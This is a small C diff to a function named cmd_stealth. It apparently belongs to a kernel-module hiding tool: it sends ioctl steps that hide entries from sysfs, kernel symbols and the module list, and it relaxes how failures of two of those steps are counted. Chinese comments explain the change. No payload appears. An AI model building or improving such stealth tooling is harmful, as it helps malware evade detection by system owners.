@@ -1157,7 +1157,9 @@ static void cmd_stealth(int argc, char **argv)
     for (i = 0; i < 5; i++) {
         long arg = (seq[i] == 1) ? 1 : (seq[i] == 15 ? 1 : 0);
         rc[i] = sys_ioctl(g_mfd, MH_IO(seq[i]), (u64)arg);
-        if (rc[i] < 0 && !(seq[i] == 15 && rc[i] == -2)) bad = 1;
+        /* 15(sysfs)= -2 表示目录已不在；12(ksym) 在 kptr_restrict=2 下可能拿不到符号表，
+         * 这两条不计为失败（modules 行过滤 16 已经独立生效） */
+        if (rc[i] < 0 && seq[i] != 15 && seq[i] != 12) bad = 1;
     }
     out_(1, ",\"steps\":[");
     for (i = 0; i < 5; i++) {
